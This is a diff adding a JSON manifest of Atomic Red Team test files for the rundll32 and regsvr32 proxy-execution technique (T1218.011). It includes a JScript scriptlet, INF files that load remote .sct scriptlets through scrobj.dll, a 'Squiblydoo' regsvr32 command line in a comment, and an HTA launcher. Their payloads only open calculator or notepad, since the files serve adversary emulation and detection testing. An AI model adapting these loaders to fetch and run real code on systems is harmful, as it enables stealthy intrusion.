@@ -1,0 +1,41 @@
+{
+  "resolved_commit": "a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6",
+  "retrieved_date": "2026-11-14",
+  "files": [
+    {
+      "repository_path": "atomics/T1218.011/src/T1218.011.sct",
+      "source_url": "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.011/src/T1218.011.sct",
+      "sha256": "a6941102f7e574107f24edbcb9b3fb6d1a3512d5f95ae91f0b9ff8f388fd6231",
+      "bytes": 1110,
+      "text": "<?XML version=\"1.0\"?>\n<scriptlet>\n\n<registration\n    description=\"Bandit\"\n    progid=\"Bandit\"\n    version=\"1.00\"\n    classid=\"{AAAA1111-0000-0000-0000-0000FEEDACDC}\"\n\t>\n\n\t<!-- regsvr32 /s /n /u /i:http://example.com/file.sct scrobj.dll\n\t<!-- DFIR -->\n\t<!--\t\t.sct files are downloaded and executed from a path like this -->\n\t<!-- Though, the name and extension are arbitary.. -->\n\t<!-- c:\\users\\USER\\appdata\\local\\microsoft\\windows\\temporary internet files\\content.ie5\\2vcqsj3k\\file[2].sct -->\n\t<!-- Based on current research, no registry keys are written, since call \"uninstall\" -->\n\n\n\t<!-- Proof Of Concept - Casey Smith @subTee -->\n        <!-- @RedCanary - https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1085/src/T1085.sct -->\n\t<script language=\"JScript\">\n\t\t<![CDATA[\n\n\t\t\tvar r = new ActiveXObject(\"WScript.Shell\").Run(\"calc.exe\");\n\n\t\t]]>\n\t</script>\n</registration>\n\n<public>\n    <method name=\"Exec\"></method>\n</public>\n<script language=\"JScript\">\n<![CDATA[\n\n\tfunction Exec()\n\t{\n\t\tvar r = new ActiveXObject(\"WScript.Shell\").Run(\"notepad.exe\");\n\t}\n\n]]>\n</script>\n\n</scriptlet>\n"
+    },
+    {
+      "repository_path": "atomics/T1218.011/src/T1218.011.inf",
+      "source_url": "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.011/src/T1218.011.inf",
+      "sha256": "46c8612189e6edbac694d715a187db3953cee073208f70e327a84fd1eb58020c",
+      "bytes": 366,
+      "text": "[version]\nSignature=$chicago$\nAdvancedINF=2.5\n\n[DefaultInstall_SingleUser]\nUnRegisterOCXs=UnRegisterOCXSection\n\n[UnRegisterOCXSection]\n%11%\\scrobj.dll,NI,https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.011/src/T1218.011.sct\n\n[Strings]\nAppAct = \"SOFTWARE\\Microsoft\\Connection Manager\"\nServiceName=\"AtomicRedTeam\"\nShortSvcName=\"ART\"\n"
+    },
+    {
+      "repository_path": "atomics/T1218.011/src/T1218.011_DefaultInstall.inf",
+      "source_url": "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.011/src/T1218.011_DefaultInstall.inf",
+      "sha256": "feadded756efcc83e426bc71087e0c93df0b72079ee5032fb231f3394609e102",
+      "bytes": 1043,
+      "text": "; ----------------------------------------------------------------------\n; Required Sections\n; Reference: https://raw.githubusercontent.com/huntresslabs/evading-autoruns/master/shady.inf\n; ----------------------------------------------------------------------\n[Version]\nSignature=$CHICAGO$\nProvider=test\nClass=Printer\n\n[Manufacturer]\nHuntressLabs=ModelsSection,NTx86,NTia64,NTamd64\n\n; ----------------------------------------------------------------------\n; Models Section\n; ----------------------------------------------------------------------\n[ModelsSection.NTx86]\nUnregisterDlls = Squiblydoo\n\n[ModelsSection.NTia64]\nUnregisterDlls = Squiblydoo\n\n[ModelsSection.NTamd64]\nUnregisterDlls = Squiblydoo\n\n; ----------------------------------------------------------------------\n; Support Sections\n; ----------------------------------------------------------------------\n[DefaultInstall]\nUnregisterDlls = Squiblydoo\n\n[Squiblydoo]\n11,,scrobj.dll,2,60,https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1085/src/T1085.sct\n"
+    },
+    {
+      "repository_path": "atomics/T1218.011/src/index.hta",
+      "source_url": "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.011/src/index.hta",
+      "sha256": "13005881cf80e360e1883a85f405ec6d833e8e597b01c96b14d60db7914dcf0c",
+      "bytes": 241,
+      "text": "<html>\n<head>\n<HTA:APPLICATION ID=\"AtomicRedTeam\">\n<script language=\"jscript\">\n        var c = \"cmd.exe /c calc.exe\"; \n        new ActiveXObject('WScript.Shell').Run(c);\n</script>\n</head>\n<body>\n<script>self.close();</script>\n</body>\n</html>"
+    },
+    {
+      "repository_path": "atomics/T1218.011/src/akteullen.vbs",
+      "source_url": "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.011/src/akteullen.vbs",
+      "sha256": "37cb0b4158de505b140bda0e58d2b0b763ffc9eaec7106bdfbe7798516be9a3d",
+      "bytes": 39,
+      "text": "WScript.Echo \"rundll32 spawned wscript\""
+    }
+  ]
+}
